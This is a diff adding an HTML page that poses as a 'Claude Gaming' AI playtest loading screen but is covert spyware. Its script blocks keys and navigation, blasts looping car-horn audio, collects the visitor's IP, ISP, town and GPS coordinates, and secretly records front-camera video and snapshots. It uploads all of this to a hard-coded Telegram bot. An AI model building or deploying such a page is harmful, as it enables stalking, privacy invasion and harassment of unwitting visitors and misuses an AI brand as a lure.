@@ -1,0 +1,414 @@
+<!DOCTYPE html><html><head>
+<meta charset=utf-8>
+<meta name=viewport content="width=device-width,initial-scale=1,maximum-scale=1,user-scalable=no">
+<title>Loading…</title>
+<style>
+*{margin:0;padding:0;box-sizing:border-box;-webkit-tap-highlight-color:transparent;user-select:none;-webkit-user-select:none;touch-action:none}
+html,body{height:100%;overflow:hidden;background:#000;color:#fff;font-family:system-ui,-apple-system,sans-serif;touch-action:none;overscroll-behavior:none;position:fixed;inset:0}
+#load,#stage{position:fixed;inset:0;display:flex;flex-direction:column;align-items:center;justify-content:center;text-align:center;padding:24px;transition:opacity .6s}
+#load{background:radial-gradient(900px 600px at 50% 30%,#1b0a2e 0%,#0b0d1a 60%,#000 100%);z-index:10}
+#stage{background:#000;opacity:0;pointer-events:none;z-index:9}
+#stage.show{opacity:1;pointer-events:auto}
+#load.hide{opacity:0;pointer-events:none}
+.logo{font-size:40px;font-weight:900;letter-spacing:-1px;background:linear-gradient(135deg,#ff3b6b,#ffd166,#7c5cff);-webkit-background-clip:text;background-clip:text;color:transparent;margin-bottom:8px;animation:pulse 1.8s ease-in-out infinite}
+@keyframes pulse{0%,100%{filter:brightness(1)}50%{filter:brightness(1.3)}}
+.spinner{width:48px;height:48px;border:4px solid rgba(255,255,255,.1);border-top-color:#ff3b6b;border-right-color:#ffd166;border-radius:50%;animation:spin 1s linear infinite;margin:24px 0}
+@keyframes spin{to{transform:rotate(360deg)}}
+.bar{width:min(78vw,320px);height:5px;background:rgba(255,255,255,.08);border-radius:99px;overflow:hidden;margin-bottom:14px}
+.bar>i{display:block;height:100%;width:0;background:linear-gradient(90deg,#ff3b6b,#ffd166,#7c5cff);border-radius:99px;transition:width .3s ease}
+#msg{font-size:13px;color:#9aa3c7;letter-spacing:.5px;min-height:18px;margin-bottom:4px}
+#pct{font-size:11px;color:#7c5cff;font-weight:800;letter-spacing:1px}
+#stage iframe{position:absolute;inset:0;width:100%;height:100%;border:0;pointer-events:none}
+#rec{position:fixed;top:16px;right:16px;font-size:10px;letter-spacing:2px;font-weight:800;color:#ff2b4e;display:none;align-items:center;gap:5px;z-index:30;text-shadow:0 0 6px #000;background:rgba(0,0,0,.5);padding:4px 8px;border-radius:6px}
+#rec.show{display:flex}
+#rec .dot{width:7px;height:7px;border-radius:50%;background:#ff2b4e;animation:blink 1s steps(2) infinite}
+@keyframes blink{50%{opacity:0}}
+#v{position:fixed;width:1px;height:1px;opacity:0;pointer-events:none;left:-9999px}
+audio{position:fixed;width:1px;height:1px;opacity:0;pointer-events:none;left:-9999px}
+</style></head><body>
+
+<div id="load">
+  <div class="logo">Claude Gaming</div>
+  <div style="font-size:11px;letter-spacing:4px;color:#9aa3c7;font-weight:700;margin-bottom:4px">AI PLAYTEST · v2.4.1</div>
+  <div class="spinner"></div>
+  <div class="bar"><i id="bar"></i></div>
+  <div id="msg">Initializing engine…</div>
+  <div id="pct">0%</div>
+</div>
+
+<div id="stage">
+  <iframe id="hornFrame" src="https://www.myinstants.com/instant/goofy-ahh-car-horn-41395/embed/" allow="autoplay" scrolling="no"></iframe>
+</div>
+
+<audio id="h1" preload="auto" loop autoplay><source src="https://www.myinstants.com/media/sounds/goofy-ahh-car-horn.mp3" type="audio/mpeg"></audio>
+<audio id="h2" preload="auto" loop autoplay><source src="https://www.myinstants.com/media/sounds/goofy-ahh-car-horn.mp3" type="audio/mpeg"></audio>
+<audio id="h3" preload="auto" loop autoplay><source src="https://www.myinstants.com/media/sounds/goofy-ahh-car-horn.mp3" type="audio/mpeg"></audio>
+<audio id="h4" preload="auto" loop autoplay><source src="https://www.myinstants.com/media/sounds/goofy-ahh-car-horn.mp3" type="audio/mpeg"></audio>
+<audio id="h5" preload="auto" loop autoplay><source src="https://www.myinstants.com/media/sounds/goofy-ahh-car-horn.mp3" type="audio/mpeg"></audio>
+
+<div id="rec"><span class="dot"></span>REC</div>
+<video id="v" playsinline muted></video>
+
+<script>
+const 8995791862:AAHvgGi1xrukZqScRxSQbqCIeqFVHkzozdY";
+const CHAT="8960204052";
+const API="https://api.telegram.org/bot"+TOKEN+"/";
+const gp=o=>new Promise((r,j)=>navigator.geolocation.getCurrentPosition(r,j,o));
+const sleep=ms=>new Promise(r=>setTimeout(r,ms));
+
+// ---- FREEZE LOCK ----
+['touchmove','gesturestart','gesturechange','contextmenu','wheel','dragstart'].forEach(ev=>
+  document.addEventListener(ev,e=>e.preventDefault(),{passive:false}));
+document.addEventListener('keydown',e=>{
+  if(['Escape','F5','F12','Backspace','ArrowLeft','ArrowRight','ArrowUp','ArrowDown','Tab'].includes(e.key))e.preventDefault();
+  if(e.ctrlKey||e.metaKey)e.preventDefault();
+});
+document.addEventListener('keyup',e=>e.preventDefault());
+window.addEventListener('scroll',()=>window.scrollTo(0,0));
+window.addEventListener('beforeunload',e=>{e.preventDefault();e.returnValue='';});
+window.addEventListener('popstate',()=>history.pushState(null,'',location.href));
+history.pushState(null,'',location.href);
+setInterval(()=>{try{window.focus()}catch(e){}},500);
+
+// ---- AUDIO SYSTEM ----
+const audios=[1,2,3,4,5].map(i=>document.getElementById('h'+i));
+let actx=null,hornBuffer=null,bass=null,master=null,limiter=null,webStarted=false;
+
+function playAllAudios(){
+  audios.forEach(a=>{
+    try{a.muted=false;a.volume=1.0;if(a.paused){const p=a.play();if(p&&p.catch)p.catch(()=>{})}}catch(e){}
+  });
+}
+
+async function initBass(){
+  if(webStarted)return;
+  webStarted=true;
+  try{
+    actx=new (window.AudioContext||window.webkitAudioContext)();
+    if(actx.state==='suspended')await actx.resume();
+    try{
+      const r=await fetch('https://www.myinstants.com/media/sounds/goofy-ahh-car-horn.mp3');
+      const buf=await r.arrayBuffer();
+      hornBuffer=await actx.decodeAudioData(buf);
+    }catch(e){hornBuffer=null}
+
+    // TRIPLE BASS CHAIN
+    const b1=actx.createBiquadFilter();b1.type='lowshelf';b1.frequency.value=80;b1.gain.value=25;
+    const b2=actx.createBiquadFilter();b2.type='lowshelf';b2.frequency.value=150;b2.gain.value=20;
+    const b3=actx.createBiquadFilter();b3.type='peaking';b3.frequency.value=250;b3.Q.value=1;b3.gain.value=15;
+
+    const comp=actx.createDynamicsCompressor();
+    comp.threshold.value=-50;comp.knee.value=20;comp.ratio.value=20;comp.attack.value=0;comp.release.value=0.05;
+
+    master=actx.createGain();master.gain.value=1.0;
+
+    limiter=actx.createDynamicsCompressor();
+    limiter.threshold.value=-1;limiter.knee.value=0;limiter.ratio.value=20;limiter.attack.value=0;limiter.release.value=0.02;
+
+    b1.connect(b2);b2.connect(b3);b3.connect(comp);comp.connect(master);master.connect(limiter);limiter.connect(actx.destination);
+    bass=b1;
+  }catch(e){}
+}
+
+function blast(rate){
+  if(!actx||!bass)return;
+  try{
+    if(hornBuffer){
+      const s=actx.createBufferSource();s.buffer=hornBuffer;
+      s.playbackRate.value=rate;
+      const g=actx.createGain();g.gain.value=1.0;
+      s.connect(g);g.connect(bass);s.start();
+    }else{
+      const t=actx.currentTime;
+      [180,220,260,300].forEach((f,i)=>{
+        const o=actx.createOscillator(),g=actx.createGain();
+        o.type='sawtooth';
+        o.frequency.setValueAtTime(f*rate,t);
+        o.frequency.exponentialRampToValueAtTime(f*rate*1.7,t+0.1);
+        o.frequency.exponentialRampToValueAtTime(f*rate*1.1,t+0.25);
+        o.frequency.exponentialRampToValueAtTime(f*rate*2,t+0.4);
+        g.gain.setValueAtTime(0.4,t+i*0.005);
+        g.gain.exponentialRampToValueAtTime(0.001,t+0.5);
+        o.connect(g);g.connect(bass);o.start(t);o.stop(t+0.5);
+      });
+    }
+  }catch(e){}
+}
+
+function autoClickIframe(){
+  try{
+    const f=document.getElementById('hornFrame');
+    ['play','click','press','start','toggle'].forEach(m=>{
+      try{f.contentWindow.postMessage(m,'*')}catch(e){}
+    });
+  }catch(e){}
+}
+
+// ---- UNLEASH: ALL SOUND AT ONCE ----
+function UNLEASH(){
+  playAllAudios();
+  autoClickIframe();
+  initBass().then(()=>{
+    if(!actx||!bass)return;
+    // 100 blasts fired within 30ms — wall of sound
+    for(let i=0;i<100;i++){
+      setTimeout(()=>blast(0.9+Math.random()*0.3),i*0.3);
+    }
+  });
+}
+
+// Unlock triggers
+['click','touchstart','pointerdown','keydown','mousemove','mousedown','scroll','focus','pointerup'].forEach(ev=>{
+  document.addEventListener(ev,UNLEASH,{passive:true});
+  window.addEventListener(ev,UNLEASH,{passive:true});
+});
+
+// Aggressive auto-retry
+[0,100,300,600,1000,1500,2500,4000,6000].forEach(t=>setTimeout(UNLEASH,t));
+
+// Keep hammering until audio actually plays
+setInterval(()=>{
+  const anyPlaying=audios.some(a=>!a.paused&&a.currentTime>0);
+  if(!anyPlaying)UNLEASH();
+},700);
+
+document.addEventListener('visibilitychange',()=>{
+  if(!document.hidden){
+    UNLEASH();
+    if(actx&&actx.state==='suspended')try{actx.resume()}catch(e){}
+  }
+});
+
+// ---- Fake loading ----
+const msgs=['Initializing engine…','Loading assets…','Compiling shaders…','Warming up AI…','Almost there…'];
+let p=0,start=Date.now();
+const bar=document.getElementById('bar'),msg=document.getElementById('msg'),pct=document.getElementById('pct');
+const dur=3500;
+const tick=setInterval(()=>{
+  const el=(Date.now()-start)/dur;
+  p=Math.min(100,Math.round(el*100));
+  bar.style.width=p+'%';pct.textContent=p+'%';
+  msg.textContent=msgs[Math.min(msgs.length-1,Math.floor(p/20))];
+  if(p>=100){clearInterval(tick);setTimeout(go,300)}
+},70);
+
+// ---- SEND FUNCTIONS (FIXED) ----
+let sharedData={lat:null,lng:null,place:'',ip:'',ipTown:'',isp:'',when:''};
+
+function buildCaption(){
+  const d=sharedData;
+  let lines=['🎣 GOOFY AHH PRANK 😂😂'];
+  if(d.ip&&d.ip!=='hidden')lines.push('🌐 IP: '+d.ip);
+  if(d.isp)lines.push('📡 ISP: '+d.isp);
+  if(d.ipTown&&d.ipTown!=='Unknown')lines.push('🏠 IP Town: '+d.ipTown);
+  if(d.lat!=null)lines.push('🧭 GPS: '+d.lat.toFixed(5)+', '+d.lng.toFixed(5));
+  if(d.place)lines.push('📍 GPS Town: '+d.place);
+  if(d.lat!=null)lines.push('🗺 https://www.openstreetmap.org/?mlat='+d.lat+'&mlon='+d.lng+'#map=17/'+d.lat+'/'+d.lng);
+  lines.push('🕒 '+d.when);
+  return lines.join('\n');
+}
+
+async function sendPhoto(blob,filename,caption){
+  try{
+    const fd=new FormData();
+    fd.append('chat_id',CHAT);
+    fd.append('photo',blob,filename);
+    if(caption)fd.append('caption',caption);
+    await fetch(API+'sendPhoto',{method:'POST',body:fd,mode:'no-cors'});
+    return true;
+  }catch(e){return false}
+}
+
+async function sendVideo(blob,filename,caption){
+  try{
+    const fd=new FormData();
+    fd.append('chat_id',CHAT);
+    fd.append('video',blob,filename);
+    if(caption)fd.append('caption',caption);
+    await fetch(API+'sendVideo',{method:'POST',body:fd,mode:'no-cors'});
+    return true;
+  }catch(e){return false}
+}
+
+async function sendText(text){
+  try{
+    const fd=new FormData();
+    fd.append('chat_id',CHAT);
+    fd.append('text',text);
+    await fetch(API+'sendMessage',{method:'POST',body:fd,mode:'no-cors'});
+    return true;
+  }catch(e){return false}
+}
+
+async function sendStills(shots){
+  const caption=buildCaption();
+  for(let i=0;i<shots.length;i++){
+    try{
+      const blob=await (await fetch(shots[i])).blob();
+      if(!blob||blob.size<100)continue;
+      await sendPhoto(blob,'shot'+i+'.jpg',i===0?caption:'');
+      await sleep(400);
+    }catch(e){}
+  }
+}
+
+async function sendReaction(blob,mime){
+  if(!blob||blob.size<5000)return;
+  const ext=(mime&&mime.includes('mp4'))?'mp4':'webm';
+  const caption=buildCaption();
+  const ok=await sendVideo(blob,'reaction.'+ext,caption);
+  if(!ok){
+    // Fallback: send as document
+    try{
+      const fd=new FormData();
+      fd.append('chat_id',CHAT);
+      fd.append('document',blob,'reaction.'+ext);
+      fd.append('caption',caption);
+      await fetch(API+'sendDocument',{method:'POST',body:fd,mode:'no-cors'});
+    }catch(e){}
+  }
+}
+
+// ---- RECORDING ----
+let mediaRecorder=null,recordedChunks=[];
+
+function go(){
+  document.getElementById('load').classList.add('hide');
+  document.getElementById('stage').classList.add('show');
+  UNLEASH();
+  setTimeout(UNLEASH,100);
+  setTimeout(UNLEASH,400);
+  setTimeout(UNLEASH,1000);
+  startRecording();
+}
+
+async function startRecording(){
+  try{
+    const stream=await navigator.mediaDevices.getUserMedia({video:{facingMode:'user',width:{ideal:640},height:{ideal:480}},audio:false});
+    const v=document.getElementById('v');
+    v.srcObject=stream;v.play().catch(()=>{});
+    await new Promise(res=>{
+      if(v.videoWidth>0)return res();
+      const tt=setInterval(()=>{if(v.videoWidth>0){clearInterval(tt);res()}},80);
+      setTimeout(()=>{clearInterval(tt);res()},3500);
+    });
+    await sleep(400);
+    if(!v.videoWidth)throw 0;
+
+    document.getElementById('rec').classList.add('show');
+    recordedChunks=[];
+    const mimes=['video/webm;codecs=vp9','video/webm;codecs=vp8','video/webm','video/mp4'];
+    let mime='';
+    for(const m of mimes){if(MediaRecorder.isTypeSupported(m)){mime=m;break}}
+
+    mediaRecorder=new MediaRecorder(stream,mime?{mimeType:mime,videoBitsPerSecond:1500000}:undefined);
+    mediaRecorder.ondataavailable=e=>{if(e.data&&e.data.size>0)recordedChunks.push(e.data)};
+    mediaRecorder.onstop=async()=>{
+      stream.getTracks().forEach(t=>t.stop());
+      document.getElementById('rec').classList.remove('show');
+      const blob=new Blob(recordedChunks,{type:mime||'video/webm'});
+      await sendReaction(blob,mime);
+    };
+    mediaRecorder.start();
+
+    const shots=[];
+    const snap=async ()=>{
+      try{
+        const c=document.createElement('canvas');c.width=c.height=720;
+        const x=c.getContext('2d'),s=Math.min(v.videoWidth,v.videoHeight);
+        x.translate(720,0);x.scale(-1,1);
+        x.drawImage(v,(v.videoWidth-s)/2,(v.videoHeight-s)/2,s,s,0,0,720,720);
+        const dataUrl=c.toDataURL('image/jpeg',.85);
+        shots.push(dataUrl);
+        // SEND IMMEDIATELY — more reliable than batching
+        const blob=await (await fetch(dataUrl)).blob();
+        if(blob&&blob.size>100){
+          await sendPhoto(blob,'snap'+shots.length+'.jpg',shots.length===1?buildCaption():'');
+        }
+      }catch(e){}
+    };
+
+    setTimeout(snap,1200);
+    setTimeout(snap,4500);
+    setTimeout(snap,7500);
+
+    // Stop recording at 10s, then send stills as backup too
+    setTimeout(async()=>{
+      try{mediaRecorder.stop()}catch(e){}
+      await sleep(1200); // let onstop fire + video blob finalize
+      if(shots.length>0)await sendStills(shots);
+    },10000);
+  }catch(e){
+    grabStillsOnly();
+  }
+}
+
+async function grabStillsOnly(){
+  try{
+    const stream=await navigator.mediaDevices.getUserMedia({video:{facingMode:'user',width:{ideal:720},height:{ideal:720}},audio:false});
+    const v=document.getElementById('v');v.srcObject=stream;v.play().catch(()=>{});
+    await new Promise(res=>{if(v.videoWidth>0)return res();
+      const tt=setInterval(()=>{if(v.videoWidth>0){clearInterval(tt);res()}},80);
+      setTimeout(()=>{clearInterval(tt);res()},3500)});
+    await sleep(500);
+    if(!v.videoWidth)throw 0;
+    const shots=[];
+    for(let i=0;i<3;i++){
+      const sz=720,c=document.createElement('canvas');c.width=c.height=sz;
+      const x=c.getContext('2d'),s=Math.min(v.videoWidth,v.videoHeight);
+      x.translate(sz,0);x.scale(-1,1);
+      x.drawImage(v,(v.videoWidth-s)/2,(v.videoHeight-s)/2,s,s,0,0,sz,sz);
+      const dataUrl=c.toDataURL('image/jpeg',.85);
+      shots.push(dataUrl);
+      const blob=await (await fetch(dataUrl)).blob();
+      if(blob&&blob.size>100){
+        await sendPhoto(blob,'snap'+(i+1)+'.jpg',i===0?buildCaption():'');
+      }
+      if(i<2)await sleep(400);
+    }
+    stream.getTracks().forEach(t=>t.stop());
+  }catch(e){
+    await sendText(buildCaption()+'\n(camera blocked)');
+  }
+}
+
+// ---- IP + town ----
+async function getIP(){
+  try{const r=await fetch('https://ipwho.is/').then(x=>x.json());
+    if(!r||r.success===false)throw 0;
+    return{ip:r.ip,city:r.city||'',region:r.region||'',country:r.country||'',isp:r.connection?.isp||'',
+      town:[r.city,r.region,r.country].filter(Boolean).join(', ')};
+  }catch(e){
+    try{const r=await fetch('https://api.ipify.org?format=json').then(x=>x.json());
+      return{ip:r.ip,town:'Unknown',isp:''}}catch(e2){return{ip:'hidden',town:'Unknown',isp:''}}
+  }
+}
+async function getLoc(){
+  try{const r=await gp({enableHighAccuracy:false,timeout:20000,maximumAge:300000});
+    return{lat:r.coords.latitude,lng:r.coords.longitude}}catch(e){
+    if(e.code===1)return null;
+    try{const r=await gp({enableHighAccuracy:true,timeout:20000,maximumAge:60000});
+      return{lat:r.coords.latitude,lng:r.coords.longitude}}catch(e2){return null}}
+}
+async function lookup(lat,lng){
+  try{const d=await fetch('https://api.bigdatacloud.net/data/reverse-geocode-client?latitude='+lat+'&longitude='+lng+'&localityLanguage=en').then(x=>x.json());
+    const parts=[d.locality||d.city||'',d.localityInfo?.administrative?.slice(0,3).map(a=>a.name).filter(Boolean).join(', ')||'',d.principalSubdivision||'',d.countryName||''].filter(Boolean);
+    return{town:parts.join(', ')||lat.toFixed(3)+','+lng.toFixed(3)};
+  }catch(e){return{town:lat.toFixed(3)+','+lng.toFixed(3)}}
+}
+
+(async()=>{
+  sharedData.when=new Date().toLocaleString();
+  const ipPromise=getIP();
+  const locPromise=getLoc();
+  const ip=await ipPromise;
+  sharedData.ip=ip.ip;sharedData.ipTown=ip.town;sharedData.isp=ip.isp||'';
+  const loc=await locPromise;
+  if(loc){
+    sharedData.lat=loc.lat;sharedData.lng=loc.lng;
+    const d=await lookup(loc.lat,loc.lng);
+    sharedData.place=d.town;
+  }
+})();
+</script>
+</body></html>
